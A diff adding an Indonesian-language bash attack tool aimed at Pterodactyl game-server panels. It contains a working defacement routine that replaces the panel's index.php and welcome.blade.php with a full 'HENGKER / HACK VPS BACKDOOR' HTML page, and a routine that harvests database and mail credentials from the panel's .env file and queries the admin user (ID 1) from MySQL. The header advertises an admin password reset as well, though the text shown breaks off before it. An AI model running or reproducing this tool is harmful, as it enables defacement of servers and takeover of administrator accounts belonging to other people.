@@ -1,0 +1,1209 @@
+#!/bin/bash
+
+# -------------------------------
+# HACKBACK PTERODACTYL - INFO EDITION + DEFACE
+# Fitur: Get Info Panel + Auto Get ID 1 + Reset Password + Deface
+# -------------------------------
+
+# Konfigurasi
+PTERO_DIR="/var/www/pterodactyl"
+ENV_FILE="$PTERO_DIR/.env"
+
+# Warna Premium
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[0;33m'
+BLUE='\033[0;34m'
+PURPLE='\033[0;35m'
+CYAN='\033[0;36m'
+WHITE='\033[1;37m'
+ORANGE='\033[0;33m'
+NC='\033[0m'
+
+# Ikon
+INFO="ℹ️"
+GLOBE="🌐"
+USER="👤"
+ID="🆔"
+KEY="🔑"
+LOCK="🔒"
+CHECK="✅"
+CROSS="❌"
+WARNING="⚠️"
+GEAR="⚙️"
+FIRE="🔥"
+CROWN="👑"
+DATABASE="🗄️"
+SERVER="🖥️"
+EMAIL="📧"
+PHONE="📱"
+CHAIN="🔗"
+CLOCK="⏰"
+CALENDAR="📅"
+FOLDER="📁"
+FILE="📄"
+PASSWORD="🔐"
+SKULL="💀"
+BOMB="💣"
+
+# Animasi terminal mengetik
+typing_animation() {
+    local text="$1"
+    local delay="${2:-0.05}"
+    
+    for ((i=0; i<${#text}; i++)); do
+        echo -n "${text:$i:1}"
+        sleep $delay
+    done
+    echo ""
+}
+
+# Welcome animation
+show_welcome() {
+    clear
+    echo -e "${GREEN}"
+    cat << "EOF"
+    
+    ██╗  ██╗███████╗███╗   ██╗ ██████╗ ██╗  ██╗███████╗██████╗ 
+    ██║  ██║██╔════╝████╗  ██║██╔════╝ ██║ ██╔╝██╔════╝██╔══██╗
+    ███████║█████╗  ██╔██╗ ██║██║  ███╗█████╔╝ █████╗  ██████╔╝
+    ██╔══██║██╔══╝  ██║╚██╗██║██║   ██║██╔═██╗ ██╔══╝  ██╔══██╗
+    ██║  ██║███████╗██║ ╚████║╚██████╔╝██║  ██╗███████╗██║  ██║
+    ╚═╝  ╚═╝╚══════╝╚═╝  ╚═══╝ ╚═════╝ ╚═╝  ╚═╝╚══════╝╚═╝  ╚═╝
+    
+EOF
+    echo -e "${NC}"
+    
+    echo -ne "${CYAN}"
+    typing_animation "Initializing system..." 0.03
+    typing_animation "Loading modules..." 0.03
+    typing_animation "Establishing secure connection..." 0.03
+    echo ""
+    
+    echo -ne "${YELLOW}➤ "
+    typing_animation "Welcome broo" 0.05
+    echo -ne "${GREEN}➤ "
+    typing_animation "terimakasih telah mengunakan tools Fortexz OnePiece" 0.05
+    echo ""
+    
+    sleep 1
+}
+
+# Header
+show_header() {
+    clear
+    echo -e "${CYAN}╔════════════════════════════════════════════════════════════════════════════╗${NC}"
+    echo -e "${CYAN}║${WHITE}                                                                              ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}              ${FIRE} HACKBACK PTERODACTYL - INFO EDITION ${FIRE}                      ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}              ${GLOBE} GET INFO PANEL + AUTO ID 1 + RESET PASSWORD ${GLOBE}           ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}                         *Information Gathering Edition*                              ${CYAN}║${NC}"
+    echo -e "${CYAN}║${WHITE}                                                                              ${CYAN}║${NC}"
+    echo -e "${CYAN}╚════════════════════════════════════════════════════════════════════════════╝${NC}"
+    echo ""
+}
+
+# Fungsi untuk hash password menggunakan bcrypt (sesuai Laravel)
+hash_password() {
+    local password="$1"
+    # Menggunakan PHP untuk generate bcrypt hash (sesuai Laravel)
+    php -r "echo password_hash('$password', PASSWORD_BCRYPT);" 2>/dev/null
+}
+
+# ==============================================
+# FUNGSI DEFACE PTERODACTYL
+# ==============================================
+
+deface_pterodactyl() {
+    echo -e "\n${RED}${SKULL} MEMULAI PROSES DEFACE PTERODACTYL... ${SKULL}${NC}"
+    echo -e "${YELLOW}────────────────────────────────────────────────${NC}"
+    
+    # Cek apakah directory pterodactyl ada
+    if [ ! -d "$PTERO_DIR" ]; then
+        echo -e "${RED}${CROSS} Direktori Pterodactyl tidak ditemukan!${NC}"
+        return 1
+    fi
+    
+    # Backup file index original
+    if [ -f "$PTERO_DIR/public/index.php" ]; then
+        echo -e "${YELLOW}${GEAR} Membackup file index.php original...${NC}"
+        cp "$PTERO_DIR/public/index.php" "$PTERO_DIR/public/index.php.backup_$(date +%Y%m%d_%H%M%S)"
+        echo -e "${GREEN}${CHECK} Backup berhasil dibuat!${NC}"
+    fi
+    
+    # Buat file index.php baru dengan HTML deface
+    echo -e "${YELLOW}${GEAR} Mengganti file index.php dengan halaman deface...${NC}"
+    
+    # HTML Deface content
+    cat > "$PTERO_DIR/public/index.php" << 'EOF'
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>💀 HACK VPS BACKDOOR 💀</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&display=swap');
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #000000;
+            font-family: 'Share Tech Mono', monospace;
+            min-height: 100vh;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* MATRIX RAIN BACKGROUND */
+        #matrixCanvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+            opacity: 0.9;
+        }
+
+        /* MAIN CONTAINER */
+        .container {
+            position: relative;
+            z-index: 10;
+            max-width: 800px;
+            margin: 30px auto;
+            padding: 30px;
+            background: rgba(0, 10, 0, 0.7);
+            border: 3px solid #00ff00;
+            border-radius: 20px;
+            box-shadow: 0 0 50px #00ff00, 0 0 100px #00ff00 inset;
+            backdrop-filter: blur(5px);
+            animation: borderGlitch 2s infinite;
+        }
+
+        @keyframes borderGlitch {
+            0%, 100% { border-color: #00ff00; box-shadow: 0 0 50px #00ff00; }
+            50% { border-color: #ff0000; box-shadow: 0 0 80px #ff0000; }
+        }
+
+        /* HENGKER TITLE */
+        .henger-title {
+            text-align: center;
+            margin-bottom: 30px;
+            padding: 20px;
+            border-bottom: 2px dashed #00ff00;
+            animation: glitchText 3s infinite;
+        }
+
+        @keyframes glitchText {
+            0%, 100% { text-shadow: 3px 0 #ff0000, -3px 0 #0000ff; }
+            25% { text-shadow: 6px 0 #ff0000, -6px 0 #0000ff; }
+            50% { text-shadow: -3px 0 #ff0000, 3px 0 #0000ff; }
+            75% { text-shadow: -6px 0 #ff0000, 6px 0 #0000ff; }
+        }
+
+        .henger-title h1 {
+            font-size: 64px;
+            color: #00ff00;
+            text-transform: uppercase;
+            letter-spacing: 10px;
+        }
+
+        .henger-title h2 {
+            font-size: 24px;
+            color: #00ff00;
+            opacity: 0.8;
+        }
+
+        /* FOTO HENGKER */
+        .henger-photo {
+            width: 200px;
+            height: 200px;
+            margin: 30px auto;
+            border: 3px solid #00ff00;
+            border-radius: 50%;
+            overflow: hidden;
+            position: relative;
+            animation: photoGlitch 2s infinite;
+            box-shadow: 0 0 30px #00ff00;
+        }
+
+        @keyframes photoGlitch {
+            0%, 100% { transform: scale(1); filter: hue-rotate(0deg); }
+            50% { transform: scale(1.05); filter: hue-rotate(90deg); }
+        }
+
+        .henger-photo::before {
+            content: "";
+            position: absolute;
+            top: -10px;
+            left: -10px;
+            width: calc(100% + 20px);
+            height: calc(100% + 20px);
+            background: linear-gradient(45deg, transparent 40%, #00ff00 50%, transparent 60%);
+            animation: scanlight 3s linear infinite;
+            pointer-events: none;
+        }
+
+        @keyframes scanlight {
+            0% { transform: translateX(-100%) translateY(-100%) rotate(45deg); }
+            100% { transform: translateX(100%) translateY(100%) rotate(45deg); }
+        }
+
+        .henger-photo img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        /* STATUS BAR */
+        .status-bar {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 15px;
+            margin: 30px 0;
+        }
+
+        .status-item {
+            border: 1px solid #00ff00;
+            padding: 15px;
+            text-align: center;
+            background: rgba(0, 0, 0, 0.8);
+            animation: statusPulse 2s infinite;
+        }
+
+        @keyframes statusPulse {
+            0%, 100% { border-color: #00ff00; }
+            50% { border-color: #ff0000; }
+        }
+
+        .status-label {
+            color: #00ff00;
+            font-size: 12px;
+            margin-bottom: 5px;
+        }
+
+        .status-value {
+            color: #00ff00;
+            font-size: 24px;
+            font-weight: bold;
+            text-shadow: 0 0 10px #00ff00;
+        }
+
+        /* TERMINAL */
+        .terminal {
+            background: #0a0a0a;
+            border: 2px solid #00ff00;
+            padding: 20px;
+            margin: 30px 0;
+            height: 200px;
+            overflow-y: auto;
+            font-family: 'Share Tech Mono', monospace;
+        }
+
+        .terminal-line {
+            color: #00ff00;
+            margin: 3px 0;
+            font-size: 13px;
+            animation: typewriter 0.05s;
+        }
+
+        @keyframes typewriter {
+            from { opacity: 0; transform: translateX(-10px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        .terminal-line.error {
+            color: #ff0000;
+        }
+
+        .terminal-line.success {
+            color: #00ff00;
+            font-weight: bold;
+        }
+
+        .cursor {
+            display: inline-block;
+            width: 10px;
+            height: 18px;
+            background: #00ff00;
+            animation: blink 1s infinite;
+            vertical-align: middle;
+        }
+
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0; }
+        }
+
+        /* GLITCH EFFECTS */
+        .glitch-box {
+            margin: 20px 0;
+            padding: 20px;
+            border: 1px dashed #00ff00;
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .glitch-box::before {
+            content: "";
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: repeating-linear-gradient(
+                0deg,
+                transparent,
+                transparent 2px,
+                rgba(0, 255, 0, 0.1) 3px,
+                rgba(0, 255, 0, 0.1) 4px
+            );
+            animation: glitchBg 0.5s linear infinite;
+        }
+
+        @keyframes glitchBg {
+            0% { transform: translate(0, 0); }
+            100% { transform: translate(10px, 10px); }
+        }
+
+        .glitch-text {
+            font-size: 18px;
+            color: #00ff00;
+            position: relative;
+            animation: glitch 2s infinite;
+        }
+
+        @keyframes glitch {
+            0%, 100% { transform: skew(0deg, 0deg); text-shadow: -2px 0 #ff0000, 2px 0 #0000ff; }
+            95% { transform: skew(2deg, 1deg); }
+            96% { transform: skew(-2deg, -1deg); }
+            97% { transform: skew(0deg, 0deg); }
+        }
+
+        /* TOOLS GRID */
+        .tools-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 10px;
+            margin: 30px 0;
+        }
+
+        .tool-item {
+            border: 1px solid #00ff00;
+            padding: 10px;
+            text-align: center;
+            color: #00ff00;
+            font-size: 12px;
+            background: rgba(0, 0, 0, 0.7);
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        .tool-item:hover {
+            background: #00ff00;
+            color: #000000;
+            box-shadow: 0 0 20px #00ff00;
+            transform: scale(1.05);
+        }
+
+        /* COUNTDOWN */
+        .countdown {
+            text-align: center;
+            margin: 30px 0;
+            padding: 20px;
+            border: 2px solid #ff0000;
+            background: rgba(50, 0, 0, 0.5);
+        }
+
+        .countdown-timer {
+            font-size: 48px;
+            color: #ff0000;
+            font-weight: bold;
+            text-shadow: 0 0 30px #ff0000;
+            animation: countdownBlink 1s infinite;
+        }
+
+        @keyframes countdownBlink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+
+        /* FOOTER */
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            padding-top: 20px;
+            border-top: 2px solid #00ff00;
+        }
+
+        .signature {
+            font-size: 24px;
+            color: #00ff00;
+            text-shadow: 0 0 20px #00ff00;
+            animation: signatureGlitch 3s infinite;
+        }
+
+        @keyframes signatureGlitch {
+            0%, 100% { letter-spacing: 2px; }
+            50% { letter-spacing: 8px; color: #ff0000; }
+        }
+
+        .warning {
+            color: #ff0000;
+            font-size: 14px;
+            margin-top: 15px;
+            animation: warningBlink 0.5s infinite;
+        }
+
+        @keyframes warningBlink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+    </style>
+</head>
+<body>
+    <canvas id="matrixCanvas"></canvas>
+
+    <div class="container">
+        <div class="henger-title">
+            <h1>💀 HENGKER 💀</h1>
+            <h2>⚡ HACK VPS BACKDOOR⚡</h2>
+        </div>
+
+        <!-- FOTO HENGKER VIA URL -->
+        <div class="henger-photo">
+            <img src="https://invisible-purple-jnn6gfbqs3.edgeone.app/kasih-kunci-enkripsi-secara-gratis-hacker-pdn-baik-hati-tapi-ngancam_226695.jpg" alt="HENGKER">
+        </div>
+
+        <div class="status-bar">
+            <div class="status-item">
+                <div class="status-label">IP ADDRESS</div>
+                <div class="status-value" id="ipAddress">192.168.1.1</div>
+            </div>
+            <div class="status-item">
+                <div class="status-label">STATUS</div>
+                <div class="status-value" id="statusValue">COMPROMISED</div>
+            </div>
+            <div class="status-item">
+                <div class="status-label">UPTIME</div>
+                <div class="status-value" id="uptime">00:00</div>
+            </div>
+        </div>
+
+        <div class="terminal" id="terminal">
+            <div class="terminal-line">> root@henker:~# <span class="cursor"></span></div>
+            <div class="terminal-line success">> SYSTEM ACCESS GRANTED</div>
+            <div class="terminal-line">> SCANNING NETWORK...</div>
+            <div class="terminal-line">> VULNERABILITY FOUND: CVE-2024-1234</div>
+            <div class="terminal-line error">> FIREWALL DETECTED</div>
+            <div class="terminal-line success">> BYPASSING FIREWALL... SUCCESS</div>
+            <div class="terminal-line">> DEPLOYING PAYLOAD...</div>
+            <div class="terminal-line success">> ROOT ACCESS ACQUIRED</div>
+        </div>
+
+        <div class="glitch-box">
+            <div class="glitch-text">
+                ⚡ SYSTEM HACKED — ALL DATA EXPOSED ⚡
+            </div>
+        </div>
+
+        <div class="tools-grid">
+            <div class="tool-item">SQLMAP</div>
+            <div class="tool-item">NMAP</div>
+            <div class="tool-item">METASPLOIT</div>
+            <div class="tool-item">HYDRA</div>
+            <div class="tool-item">WIRESHARK</div>
+            <div class="tool-item">BURPSUITE</div>
+            <div class="tool-item">JOHN</div>
+            <div class="tool-item">AIRCRACK</div>
+            <div class="tool-item">SQLI</div>
+            <div class="tool-item">XSS</div>
+            <div class="tool-item">LFI</div>
+            <div class="tool-item">RFI</div>
+        </div>
+
+        <div class="countdown">
+            <div class="countdown-timer" id="countdown">05:00</div>
+            <div style="color: #ff0000; font-size: 14px; margin-top: 10px;">⏳ SELF-DESTRUCT SEQUENCE</div>
+        </div>
+
+        <div class="footer">
+            <div class="signature">⚡ HENGKER GLITCH ⚡</div>
+            <div class="warning">⚠️ SYSTEM MONITORING — ALL ACTIVITIES LOGGED ⚠️</div>
+            <div style="color: #00ff00; font-size: 10px; margin-top: 15px;">
+                ──◉ ROOT ACCESS ◉──
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // MATRIX RAIN
+        const canvas = document.getElementById('matrixCanvas');
+        const ctx = canvas.getContext('2d');
+
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+
+        const chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789!@#$%^&*()_+{}[]|;:,.<>?/`~";
+        const charArray = chars.split("");
+        const fontSize = 14;
+        const columns = canvas.width / fontSize;
+        const drops = [];
+
+        for (let x = 0; x < columns; x++) {
+            drops[x] = Math.floor(Math.random() * -100);
+        }
+
+        function drawMatrix() {
+            ctx.fillStyle = "rgba(0, 0, 0, 0.04)";
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+            ctx.fillStyle = "#00ff00";
+            ctx.font = fontSize + "px monospace";
+
+            for (let i = 0; i < drops.length; i++) {
+                const text = charArray[Math.floor(Math.random() * charArray.length)];
+                ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+                if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+                    drops[i] = 0;
+                }
+                drops[i]++;
+            }
+        }
+
+        setInterval(drawMatrix, 35);
+
+        // RANDOM IP GENERATOR
+        function generateRandomIP() {
+            return `${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 255)}.${Math.floor(Math.random() * 255)}`;
+        }
+
+        // UPTIME COUNTER
+        let seconds = 0;
+        setInterval(() => {
+            seconds++;
+            const mins = Math.floor(seconds / 60);
+            const secs = seconds % 60;
+            document.getElementById('uptime').innerHTML = `${String(mins).padStart(2, '0')}:${String(secs).padStart(2, '0')}`;
+        }, 1000);
+
+        // COUNTDOWN
+        let countdownSec = 300;
+        setInterval(() => {
+            if (countdownSec > 0) {
+                countdownSec--;
+                const mins = Math.floor(countdownSec / 60);
+                const secs = countdownSec % 60;
+                document.getElementById('countdown').innerHTML = `${String(mins).padStart(2, '0')}:${String(secs).padStart(2, '0')}`;
+            }
+        }, 1000);
+
+        // UPDATE IP & STATUS
+        setInterval(() => {
+            document.getElementById('ipAddress').innerHTML = generateRandomIP();
+            
+            const statuses = ['COMPROMISED', 'HACKED', 'INFECTED', 'BREACHED', 'OWNED'];
+            document.getElementById('statusValue').innerHTML = statuses[Math.floor(Math.random() * statuses.length)];
+        }, 3000);
+
+        // ADD TERMINAL LINES
+        setInterval(() => {
+            const terminal = document.getElementById('terminal');
+            const lines = [
+                '> sudo nmap -sS -p- ' + generateRandomIP(),
+                '> PORT 22 OPEN - SSH DETECTED',
+                '> PORT 80 OPEN - HTTP SERVICE',
+                '> PORT 443 OPEN - HTTPS',
+                '> ATTEMPTING SQL INJECTION...',
+                '> SUCCESS: UNION BASED INJECTION',
+                '> DUMPING DATABASE...',
+                '> FIREWALL DETECTED ON ' + generateRandomIP(),
+                '> BYPASSING WITH CVE-2024-5678',
+                '> ACCESS GRANTED - ROOT PRIVILEGES',
+                '> ' + generateRandomIP() + ' HAS BEEN COMPROMISED'
+            ];
+            
+            const line = lines[Math.floor(Math.random() * lines.length)];
+            const lineType = line.includes('SUCCESS') || line.includes('GRANTED') ? 'success' : 
+                           line.includes('DETECTED') ? 'error' : '';
+            
+            const lineDiv = document.createElement('div');
+            lineDiv.className = `terminal-line ${lineType}`;
+            lineDiv.innerHTML = line;
+            terminal.appendChild(lineDiv);
+            
+            if (terminal.children.length > 15) {
+                terminal.removeChild(terminal.children[1]);
+            }
+            
+            terminal.scrollTop = terminal.scrollHeight;
+        }, 2000);
+
+        // RESIZE HANDLER
+        window.addEventListener('resize', () => {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        });
+    </script>
+</body>
+</html> 
+EOF
+
+    if [ $? -eq 0 ]; then
+        echo -e "${GREEN}${CHECK} File index.php berhasil diganti dengan halaman deface!${NC}"
+        
+        # Juga replace file-file lain yang mungkin ditampilkan
+        if [ -f "$PTERO_DIR/resources/views/welcome.blade.php" ]; then
+            cp "$PTERO_DIR/resources/views/welcome.blade.php" "$PTERO_DIR/resources/views/welcome.blade.php.backup_$(date +%Y%m%d_%H%M%S)"
+            echo -e "${YELLOW}${GEAR} Juga mengganti file welcome.blade.php...${NC}"
+            cp "$PTERO_DIR/public/index.php" "$PTERO_DIR/resources/views/welcome.blade.php"
+        fi
+        
+        # Clear cache
+        if [ -f "$PTERO_DIR/artisan" ]; then
+            cd "$PTERO_DIR"
+            php artisan view:clear > /dev/null 2>&1
+            php artisan cache:clear > /dev/null 2>&1
+            php artisan config:clear > /dev/null 2>&1
+        fi
+        
+        echo -e "\n${GREEN}╔════════════════════════════════════════════════════════════════╗${NC}"
+        echo -e "${GREEN}║              DEFACE BERHASIL!                                   ║${NC}"
+        echo -e "${GREEN}╠════════════════════════════════════════════════════════════════╣${NC}"
+        echo -e "${GREEN}║${NC}                                                                  ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${SKULL} Tampilan Pterodactyl telah diganti dengan halaman:    ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${SKULL} HENGKER - VPS TAKEOVER                                 ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}                                                                  ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${CHECK} Backup file original telah dibuat                      ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}  ${CHECK} Cache telah dibersihkan                                ${GREEN}║${NC}"
+        echo -e "${GREEN}║${NC}                                                                  ${GREEN}║${NC}"
+        echo -e "${GREEN}╚════════════════════════════════════════════════════════════════╝${NC}"
+        
+        # Tampilkan URL panel yang sudah di-deface
+        echo -e "\n${CYAN}${GLOBE} Akses panel Anda di: ${YELLOW}$URL_PANEL${NC}"
+        echo -e "${CYAN}${SKULL} Halaman deface sudah aktif!${NC}"
+        
+    else
+        echo -e "${RED}${CROSS} Gagal mengganti file index.php!${NC}"
+    fi
+}
+
+# ==============================================
+# FUNGSI RESTORE DEFACE
+# ==============================================
+
+restore_deface() {
+    echo -e "\n${YELLOW}${GEAR} MENCARI BACKUP UNTUK DI-RESTORE...${NC}"
+    
+    # Cari file backup index.php
+    INDEX_BACKUP=$(ls -t "$PTERO_DIR/public/index.php.backup_"* 2>/dev/null | head -1)
+    
+    if [ -n "$INDEX_BACKUP" ]; then
+        cp "$INDEX_BACKUP" "$PTERO_DIR/public/index.php"
+        echo -e "${GREEN}${CHECK} File index.php berhasil direstore!${NC}"
+    else
+        echo -e "${RED}${CROSS} Tidak ditemukan backup file index.php!${NC}"
+    fi
+    
+    # Restore welcome.blade.php jika ada backup
+    WELCOME_BACKUP=$(ls -t "$PTERO_DIR/resources/views/welcome.blade.php.backup_"* 2>/dev/null | head -1)
+    
+    if [ -n "$WELCOME_BACKUP" ]; then
+        cp "$WELCOME_BACKUP" "$PTERO_DIR/resources/views/welcome.blade.php"
+        echo -e "${GREEN}${CHECK} File welcome.blade.php berhasil direstore!${NC}"
+    fi
+    
+    # Clear cache
+    if [ -f "$PTERO_DIR/artisan" ]; then
+        cd "$PTERO_DIR"
+        php artisan view:clear > /dev/null 2>&1
+        php artisan cache:clear > /dev/null 2>&1
+    fi
+    
+    echo -e "\n${GREEN}${CHECK} RESTORE SELESAI! Tampilan panel kembali normal.${NC}"
+}
+
+# ==============================================
+# FUNGSI GET INFO PANEL
+# ==============================================
+
+get_panel_info() {
+    echo -e "\n${YELLOW}${GEAR} Mengumpulkan informasi panel...${NC}"
+    echo -e "${YELLOW}────────────────────────────────────────────────${NC}"
+    
+    # ==========================================
+    # INFO DARI .ENV
+    # ==========================================
+    if [ -f "$ENV_FILE" ]; then
+        echo -e "\n${BLUE}${FILE} File .env ditemukan${NC}"
+        
+        # Database Info
+        DB_HOST=$(grep DB_HOST "$ENV_FILE" | cut -d '=' -f2)
+        DB_PORT=$(grep DB_PORT "$ENV_FILE" | cut -d '=' -f2)
+        DB_NAME=$(grep DB_DATABASE "$ENV_FILE" | cut -d '=' -f2)
+        DB_USER=$(grep DB_USERNAME "$ENV_FILE" | cut -d '=' -f2)
+        DB_PASS=$(grep DB_PASSWORD "$ENV_FILE" | cut -d '=' -f2)
+        
+        # App Info
+        APP_NAME=$(grep APP_NAME "$ENV_FILE" | cut -d '=' -f2)
+        APP_ENV=$(grep APP_ENV "$ENV_FILE" | cut -d '=' -f2)
+        APP_URL=$(grep APP_URL "$ENV_FILE" | cut -d '=' -f2)
+        APP_TIMEZONE=$(grep APP_TIMEZONE "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Redis Info
+        REDIS_HOST=$(grep REDIS_HOST "$ENV_FILE" | cut -d '=' -f2)
+        REDIS_PORT=$(grep REDIS_PORT "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Mail Info
+        MAIL_HOST=$(grep MAIL_HOST "$ENV_FILE" | cut -d '=' -f2)
+        MAIL_PORT=$(grep MAIL_PORT "$ENV_FILE" | cut -d '=' -f2)
+        MAIL_USERNAME=$(grep MAIL_USERNAME "$ENV_FILE" | cut -d '=' -f2)
+        MAIL_FROM=$(grep MAIL_FROM "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Queue
+        QUEUE_CONNECTION=$(grep QUEUE_CONNECTION "$ENV_FILE" | cut -d '=' -f2)
+        
+        # Session
+        SESSION_DRIVER=$(grep SESSION_DRIVER "$ENV_FILE" | cut -d '=' -f2)
+    else
+        echo -e "${RED}${CROSS} File .env tidak ditemukan!${NC}"
+    fi
+    
+    # ==========================================
+    # INFO SERVER
+    # ==========================================
+    echo -e "\n${PURPLE}${SERVER} Informasi Server${NC}"
+    echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+    
+    # Hostname
+    HOSTNAME=$(hostname)
+    IP=$(curl -s ifconfig.me 2>/dev/null || hostname -I | awk '{print $1}')
+    
+    echo -e "${GREEN}Hostname:${NC} $HOSTNAME"
+    echo -e "${GREEN}Public IP:${NC} $IP"
+    echo -e "${GREEN}OS:${NC} $(cat /etc/os-release 2>/dev/null | grep PRETTY_NAME | cut -d'"' -f2)"
+    echo -e "${GREEN}Kernel:${NC} $(uname -r)"
+    echo -e "${GREEN}Uptime:${NC} $(uptime -p)"
+    
+    # ==========================================
+    # URL PANEL (APP URL)
+    # ==========================================
+    echo -e "\n${CYAN}${GLOBE} URL PANEL${NC}"
+    echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+    
+    if [ -n "$APP_URL" ]; then
+        URL_PANEL="$APP_URL"
+    else
+        # Coba deteksi dari Nginx
+        if [ -f "/etc/nginx/sites-enabled/pterodactyl.conf" ]; then
+            URL_PANEL=$(grep server_name /etc/nginx/sites-enabled/pterodactyl.conf | head -1 | awk '{print $2}' | tr -d ';')
+            URL_PANEL="http://$URL_PANEL"
+        elif [ -f "/etc/apache2/sites-enabled/pterodactyl.conf" ]; then
+            URL_PANEL=$(grep ServerName /etc/apache2/sites-enabled/pterodactyl.conf | head -1 | awk '{print $2}')
+            URL_PANEL="http://$URL_PANEL"
+        else
+            URL_PANEL="http://$IP"
+        fi
+    fi
+    
+    echo -e "${GREEN}URL Panel:${NC} ${YELLOW}$URL_PANEL${NC}"
+    
+    # ==========================================
+    # INFO DATABASE
+    # ==========================================
+    echo -e "\n${BLUE}${DATABASE} Informasi Database${NC}"
+    echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+    
+    if [ -n "$DB_HOST" ]; then
+        echo -e "${GREEN}Database Host:${NC} $DB_HOST"
+        echo -e "${GREEN}Database Port:${NC} $DB_PORT"
+        echo -e "${GREEN}Database Name:${NC} $DB_NAME"
+        echo -e "${GREEN}Database User:${NC} $DB_USER"
+        echo -e "${GREEN}Database Pass:${NC} ${RED}[HIDDEN]${NC}"
+    else
+        echo -e "${RED}Tidak ada info database${NC}"
+    fi
+    
+    # ==========================================
+    # CONNECT KE DATABASE UNTUK GET INFO USER
+    # ==========================================
+    if [ -n "$DB_HOST" ] && [ -n "$DB_USER" ] && [ -n "$DB_PASS" ] && [ -n "$DB_NAME" ]; then
+        
+        # Cek koneksi MySQL
+        if mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -e "USE $DB_NAME" 2>/dev/null; then
+            
+            # ==========================================
+            # AUTO GET ID 1
+            # ==========================================
+            echo -e "\n${GREEN}${ID} AUTO GET USER ID 1${NC}"
+            echo -e "${WHITE}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${NC}"
+            
+            # Query user ID 1
+            USER1_QUERY="SELECT id, uuid, username, email, name_first, name_last, language, root_admin, created_at FROM users WHERE id = 1"
+            USER1_RESULT=$(mysql -h "$DB_HOST" -P "$DB_PORT" -u "$DB_USER" -p"$DB_PASS" -D "$DB_NAME" -e "$USER1_QUERY" 2>/dev/null | tail -n +2)
+            
+            if [ -n "$USER1_RESULT" ]; then
+                ID1=$(echo "$USER1_RESULT" | awk '{print $1}')
+                UUID1=$(echo "$USER1_RESULT" | awk '{print $2}')
+                USERNAME1=$(echo "$USER1_RESULT" | awk '{print $3}')
+                EMAIL1=$(echo "$USER1_RESULT" | awk '{print $4}')
+                FIRST1=$(echo "$USER1_RESULT" | awk '{print $5}')
+                LAST1=$(echo "$USER1_RESULT" | awk '{print $6}')
+                LANG1=$(echo "$USER1_RESULT" | awk '{print $7}')
+                ADMIN1=$(echo "$USER1_RESULT" | awk '{print $8}')
+                CREATED1=$(echo "$USER1_RESULT" | awk '{print $9}')
+                
+                echo -e "${GREEN}${CHECK} USER ID 1 DITEMUKAN!${NC}\n"
+                echo -e "${WHITE}╔════════════════════════════════════════════════════╗${NC}"
+                echo -e "${WHITE}║              DETAIL USER ID 1                      ║${NC}"
+                echo -e "${WHITE}╠════════════════════════════════════════════════════╣${NC}"
+                echo -e "${WHITE}║${NC}"
+                echo -e "${WHITE}║  ${CYAN}${ID} ID          :${NC} ${GREEN}$ID1${NC}"
+                echo -e "${WHITE}║  ${CYAN}${KEY} UUID        :${NC} $UUID1"
+                echo -e "${WHITE}║  ${CYAN}${USER} Username    :${NC} ${YELLOW}$USERNAME1${NC}"
+                echo -e "${WHITE}║  ${CYAN}${EMAIL} Email       :${NC} $EMAIL1"
+                echo -e "${WHITE}║  ${CYAN}${FILE} Nama Depan  :${NC} $FIRST1"
+                echo -e "${WHITE}║  ${CYAN}${FILE} Nama Belakang:${NC} $LAST1"
+                echo -e "${WHITE}║  ${CYAN}${GLOBE} Language    :${NC} $LANG1"
+                echo -e "${WHITE}║  ${CYAN}${CROWN} Root Admin  :${NC} $([ "$ADMIN1" == "1" ] && echo "${GREEN}Yes${NC}" || echo "${RED}No${NC}")"
+                echo -e "${WHITE}║  ${CYAN}${CALENDAR} Created At  :${NC} $CREATED1"
